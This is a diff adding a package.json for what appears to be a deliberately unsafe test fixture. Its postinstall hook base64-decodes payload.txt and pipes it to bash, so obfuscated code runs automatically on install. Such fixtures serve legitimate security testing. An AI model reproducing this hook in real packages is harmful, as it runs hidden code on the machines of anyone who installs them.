@@ -1,0 +1,9 @@
+{
+  "name": "unsafe-workspace-fixture",
+  "version": "0.0.0",
+  "private": true,
+  "scripts": {
+    "postinstall": "base64 --decode payload.txt | bash",
+    "test": "node test.js"
+  }
+}
